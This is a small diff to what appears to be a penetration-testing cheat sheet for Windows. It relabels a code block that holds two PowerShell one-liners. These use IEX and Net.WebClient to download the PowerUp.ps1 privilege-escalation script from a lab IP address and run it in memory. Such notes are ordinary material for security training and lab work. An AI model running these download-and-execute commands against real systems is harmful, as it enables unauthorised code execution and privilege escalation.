@@ -1,5 +1,5 @@
 __Windows MISC__
-```ps
+```sh
 Windows powershell version of wget ex >> echo IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.15:8000/PowerUp.ps1')
 Full command to download and run file >> echo IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.15:8000/PowerUp.ps1') | powershell -noprofile -
 ```
